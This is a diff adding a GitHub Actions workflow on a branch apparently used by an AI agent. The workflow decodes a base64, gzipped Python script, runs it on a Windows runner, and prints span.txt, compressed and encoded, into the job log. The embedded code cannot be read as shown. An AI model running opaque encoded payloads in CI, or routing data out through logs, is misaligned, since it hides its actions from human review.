@@ -1,0 +1,32 @@
+name: probe-com
+on:
+  push:
+    branches: [claude/project-thread-7t22ef]
+    paths: ['.github/workflows/probe-com.yml']
+permissions:
+  contents: read
+jobs:
+  probe:
+    runs-on: windows-2025
+    timeout-minutes: 10
+    steps:
+      - name: lzx
+        shell: bash
+        run: |
+          base64 -d <<'B64' | gunzip > gen.py
+          H4sICLUkL2sCA2dlbi5weQCNVG1r2zAQ/p5fIQwBa3E9J0tDmy2fVgqDtYy2H0bdUPxybrTakpEU0qb0v+9OctxkL2yCOCfd+z13
+          J5pWact0JkvVRMys81arAoyJ2MNWtBHLMwOzKd5qlUdMmYFmi048vnJ/4YQPNkqXBhlpkNXtKgsiFuRg3f9D1jSOKKH2L0WWCwmW
+          yI1ACxuiKp01QEST2WJFBKPPnQyWgxIqZuHJhpLPBwwPuQoCR25WogZWgwwNZ5+YnCNzhBHGxUqJAkIXGXeiGuxaS2bSuVzGIAtV
+          QsidcamEAbK+k8mfLZhQx5Qo/h4gnBzPOKuUZvdMSObfJOcDtbYYTI7REFNiEhF7xKwiVmFghoRT5z0MDKV8qSRKpN7jhyThUed9
+          fLx3mezRp/tCSC951BnctlSii+vbL9+QSF2JxnvS0wQPZ5Ev3uRAt96S7tfb73/UHJ+4y4He0teeUnRQL92VshYRKzObUa4g1w3o
+          zELo0u/woqNaxKgKXkj/tXoRrzF2geuBPODxRgvUISv8o3cRZy1qlL+reDCN2AJGMUmmJwkTldNhC2wLLAqD2gAbJ5OpE62x23xz
+          xtdg2WfffpeocANNW2Owi6F5F2NbBmzYQehFz4R5PBMaCqv0cy8cBzt+Z2qhZP901dpzzJysL+S67t+/yOrwvS+MO17oInsil9eY
+          22JYUjSUZu9NNa3G0cRoiRUG6JZSp3bzKQeqqgLugekYc5/+rpqHloSSN88tdAZJnO/runpSi/zLyAU0WKDF+LgDx2HtEBlh7GVZ
+          OZx7mGmq4x9KyNBDM/KIc5K+2wHcImJv6yjWaxmmuBwegXBCc+/P8XvgYxmxImtxfuEep7Jd28WNXkNnTQtpQ49tG/sppwVAN2NL
+          lE+PZkkyX3YPoHX3wPs2L6jBDa5LKENahzF9+jTT5Oh06buI77U9FtGXo8CYNbW6hqwM+dtc4AIZ0QYZGjYs2dBgBQjdol9RkVtv
+          Jd8t4zifTTteyd/CkziFFCGubReU6VbQ/gz+xZf8X18uk8C0mYztk/1letE6H/wEzQk9mFEGAAA=
+          B64
+          python gen.py
+          echo BEGIN-span
+          gzip -9c span.txt | base64 -w 4000
+          echo END-span
